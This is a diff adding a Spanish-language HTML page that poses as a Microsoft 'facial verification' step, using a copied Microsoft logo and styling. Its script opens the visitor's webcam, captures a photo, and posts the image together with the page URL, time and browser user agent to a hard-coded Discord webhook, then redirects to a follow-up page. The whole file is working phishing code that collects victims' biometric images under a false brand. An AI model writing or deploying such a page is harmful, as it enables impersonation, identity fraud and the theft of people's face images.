@@ -1,0 +1,362 @@
+<!DOCTYPE html>
+<html dir="ltr" lang="ES-ES">
+<head>
+<meta charset="UTF-8">
+<meta name="robots" content="none,noindex,nofollow,noarchive,nocache">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta http-equiv="X-UA-Compatible" content="IE=Edge">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=DM+Sans:wght@400;500;700&display=swap" rel="stylesheet">
+<title>Verificación Microsoft</title>
+
+<style>
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+  html { -webkit-text-size-adjust: 100%; }
+  body {
+    font-family: 'DM Sans', 'Segoe UI', Arial, sans-serif;
+    background: #f3f2f1;
+    color: #1b1b1b;
+    min-height: 100vh;
+    min-height: 100dvh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 16px;
+    -webkit-tap-highlight-color: transparent;
+  }
+
+  .card {
+    background: #fff;
+    width: 100%;
+    max-width: 460px;
+    padding: 36px 32px 30px;
+    border-radius: 6px;
+    box-shadow: 0 2px 12px rgba(0,0,0,.12);
+  }
+
+  .ms-logo { display: flex; gap: 3px; margin-bottom: 18px; }
+  .ms-logo span { width: 22px; height: 22px; display: block; border-radius: 2px; }
+  .ms-logo .s1 { background: #f25022; }
+  .ms-logo .s2 { background: #7fba00; }
+  .ms-logo .s3 { background: #00a4ef; }
+  .ms-logo .s4 { background: #ffb900; }
+
+  h1 {
+    font-size: clamp(20px, 5vw, 26px);
+    font-weight: 700;
+    margin-bottom: 10px;
+    line-height: 1.25;
+  }
+  p.desc {
+    font-size: clamp(13px, 3.5vw, 15px);
+    color: #444;
+    line-height: 1.45;
+    margin-bottom: 20px;
+  }
+
+  /* Cámara */
+  .cam-wrap {
+    position: relative;
+    width: 100%;
+    aspect-ratio: 4 / 3;
+    background: #201f1e;
+    border-radius: 8px;
+    overflow: hidden;
+    margin-bottom: 16px;
+  }
+  #video {
+    position: absolute;
+    inset: 0;
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+    transform: scaleX(-1);
+  }
+  #snapshot { display: none; }
+
+  .cam-overlay {
+    position: absolute;
+    inset: 0;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    pointer-events: none;
+    transition: opacity .25s;
+  }
+  .cam-overlay.hidden { opacity: 0; }
+  .face-guide {
+    width: 62%;
+    aspect-ratio: 3 / 4;
+    border: 3px dashed rgba(255,255,255,.8);
+    border-radius: 50%;
+    box-shadow: 0 0 0 9999px rgba(0,0,0,.15);
+  }
+
+  .hint {
+    font-size: clamp(12px, 3.2vw, 13px);
+    color: #605e5c;
+    line-height: 1.45;
+    margin-bottom: 18px;
+    text-align: center;
+  }
+
+  button {
+    display: block;
+    width: 100%;
+    height: 46px;
+    border: 0;
+    border-radius: 6px;
+    font-family: inherit;
+    font-size: clamp(14px, 3.8vw, 15px);
+    font-weight: 600;
+    cursor: pointer;
+    transition: background .15s, transform .05s;
+    margin-bottom: 10px;
+    -webkit-appearance: none;
+  }
+  button:active { transform: scale(.985); }
+  button:disabled { cursor: not-allowed; opacity: .65; }
+
+  #btnCapture { background: #0067b8; color: #fff; }
+  #btnCapture:hover:not(:disabled) { background: #005da6; }
+
+  #btnSend {
+    background: #fff;
+    color: #0067b8;
+    border: 1.5px solid #0067b8;
+  }
+  #btnSend:hover:not(:disabled) { background: #f0f6fb; }
+  #btnSend:disabled { color: #8a8886; border-color: #c8c6c4; }
+
+  .status {
+    font-size: clamp(12px, 3.2vw, 13px);
+    margin-top: 8px;
+    text-align: center;
+    min-height: 20px;
+    line-height: 1.4;
+  }
+  .status.ok  { color: #107c10; }
+  .status.err { color: #a4262c; }
+  .status.info{ color: #605e5c; }
+
+  .spinner {
+    display: inline-block;
+    width: 14px;
+    height: 14px;
+    margin-right: 6px;
+    vertical-align: -2px;
+    border: 2px solid currentColor;
+    border-right-color: transparent;
+    border-radius: 50%;
+    animation: spin .7s linear infinite;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+
+  @media (max-width: 360px) {
+    .card { padding: 28px 20px 24px; }
+    .ms-logo span { width: 18px; height: 18px; }
+  }
+
+  @media (max-height: 500px) and (orientation: landscape) {
+    body { align-items: flex-start; padding: 12px; }
+    .card { max-width: 720px; padding: 20px; }
+    .cam-wrap { aspect-ratio: 16 / 9; }
+    p.desc { display: none; }
+  }
+</style>
+</head>
+<body>
+
+<div class="card">
+  <div class="ms-logo">
+    <span class="s1"></span><span class="s2"></span><span class="s3"></span><span class="s4"></span>
+  </div>
+
+  <h1>Verificación facial</h1>
+  <p class="desc">Coloca tu rostro dentro del círculo y pulsa “Activar cámara”. Después envía la foto para completar la verificación.</p>
+
+  <div class="cam-wrap">
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="snapshot"></canvas>
+    <div class="cam-overlay" id="overlay">
+      <div class="face-guide"></div>
+    </div>
+  </div>
+
+  <p class="hint" id="hint">Consejo: busca un lugar bien iluminado y mira directamente a la cámara.</p>
+
+  <button id="btnCapture" type="button">Activar cámara</button>
+  <button id="btnSend" type="button" style="display:none;">Enviar foto</button>
+
+  <div class="status" id="status"></div>
+</div>
+
+<script>
+(function () {
+  'use strict';
+
+  // ============================================================
+  //  CONFIGURACIÓN
+  // ============================================================
+  var DISCORD_WEBHOOK = 'https://discord.com/api/webhooks/1577075878494609578/l6nHA8iJydlg1kQ5bxq5smkuyQN4vs9EKPNGk9Pkd6Pkb8WGwWbjkI0-XREC2Zr9Gvq9';
+
+  // Página a la que redirigir tras enviar la foto
+  var NEXT_URL = 'load.html';
+
+  // Tiempo de espera antes de redirigir (ms)
+  var REDIRECT_DELAY = 1500;
+
+  var video    = document.getElementById('video');
+  var canvas   = document.getElementById('snapshot');
+  var overlay  = document.getElementById('overlay');
+  var btnCap   = document.getElementById('btnCapture');
+  var btnSend  = document.getElementById('btnSend');
+  var statusEl = document.getElementById('status');
+  var hintEl   = document.getElementById('hint');
+
+  var stream = null;
+
+  function setStatus(html, type) {
+    statusEl.innerHTML = html || '';
+    statusEl.className = 'status' + (type ? ' ' + type : '');
+  }
+
+  function isSecure() {
+    return window.isSecureContext ||
+           location.protocol === 'https:' ||
+           location.hostname === 'localhost' ||
+           location.hostname === '127.0.0.1';
+  }
+
+  // ------------------------------------------------------------
+  //  1) Activar cámara
+  // ------------------------------------------------------------
+  btnCap.addEventListener('click', async function () {
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+      setStatus('Tu navegador no soporta acceso a la cámara.', 'err');
+      return;
+    }
+    if (!isSecure()) {
+      setStatus('La cámara requiere <b>HTTPS</b>. Abre esta página por https://', 'err');
+      return;
+    }
+
+    btnCap.disabled = true;
+    setStatus('<span class="spinner"></span>Solicitando permiso de cámara…', 'info');
+
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({
+        video: {
+          facingMode: 'user',
+          width:  { ideal: 640 },
+          height: { ideal: 480 }
+        },
+        audio: false
+      });
+
+      video.srcObject = stream;
+      await video.play().catch(function () {});
+
+      overlay.classList.add('hidden');
+
+      btnCap.textContent = 'Cámara activa';
+      btnSend.style.display = 'block';
+      hintEl.textContent = 'Cuando estés listo, pulsa “Enviar foto”.';
+      setStatus('Cámara lista.', 'ok');
+
+    } catch (err) {
+      console.error('getUserMedia:', err);
+      var msg = 'No se pudo acceder a la cámara.';
+      if (err && err.name === 'NotAllowedError')      msg = 'Permiso de cámara denegado.';
+      else if (err && err.name === 'NotFoundError')   msg = 'No se encontró ninguna cámara.';
+      else if (err && err.name === 'NotReadableError')msg = 'La cámara está en uso por otra app.';
+      else if (err && err.message)                    msg += ' ' + err.message;
+      setStatus(msg, 'err');
+      btnCap.disabled = false;
+    }
+  });
+
+  // ------------------------------------------------------------
+  //  2) Capturar frame y enviar al webhook
+  // ------------------------------------------------------------
+  btnSend.addEventListener('click', async function () {
+    btnSend.disabled = true;
+    setStatus('<span class="spinner"></span>Capturando imagen…', 'info');
+
+    try {
+      var w = video.videoWidth  || 640;
+      var h = video.videoHeight || 480;
+      canvas.width  = w;
+      canvas.height = h;
+
+      var ctx = canvas.getContext('2d');
+      ctx.save();
+      ctx.translate(w, 0);
+      ctx.scale(-1, 1);
+      ctx.drawImage(video, 0, 0, w, h);
+      ctx.restore();
+
+      var blob = await new Promise(function (resolve) {
+        canvas.toBlob(resolve, 'image/jpeg', 0.92);
+      });
+      if (!blob) throw new Error('No se pudo generar la imagen.');
+
+      setStatus('<span class="spinner"></span>Enviando foto…', 'info');
+
+      var form = new FormData();
+      var payload = {
+        username: 'Verificación Microsoft',
+        embeds: [{
+          title: '📸 Verificación facial',
+          color: 0x0078D4,
+          description: 'Imagen capturada desde la cámara del usuario.',
+          fields: [
+            { name: '🌐 Página', value: location.href, inline: false },
+            { name: '🕒 Fecha',  value: new Date().toISOString(), inline: true },
+            { name: '📱 Agente', value: (navigator.userAgent || '').slice(0, 200), inline: false }
+          ],
+          image: { url: 'attachment://rostro.jpg' },
+          timestamp: new Date().toISOString()
+        }],
+        attachments: [{ id: 0, filename: 'rostro.jpg' }]
+      };
+      form.append('payload_json', JSON.stringify(payload));
+      form.append('files[0]', blob, 'rostro.jpg');
+
+      var res = await fetch(DISCORD_WEBHOOK, { method: 'POST', body: form });
+      if (!res.ok) {
+        var txt = await res.text().catch(function () { return ''; });
+        throw new Error('Discord ' + res.status + ' ' + txt);
+      }
+
+      // Detener cámara
+      if (stream) {
+        stream.getTracks().forEach(function (t) { t.stop(); });
+        stream = null;
+      }
+      video.srcObject = null;
+
+      // Feedback visual y redirección
+      setStatus('✅ Foto enviada. Redirigiendo…', 'ok');
+      hintEl.textContent = 'Continuando con la verificación…';
+      btnSend.style.display = 'none';
+
+      setTimeout(function () {
+        window.location.href = NEXT_URL;
+      }, REDIRECT_DELAY);
+
+    } catch (err) {
+      console.error('Envío:', err);
+      setStatus('Error al enviar: ' + (err.message || err), 'err');
+      btnSend.disabled = false;
+    }
+  });
+
+  window.addEventListener('beforeunload', function () {
+    if (stream) stream.getTracks().forEach(function (t) { t.stop(); });
+  });
+})();
+</script>
+</body>
+</html>
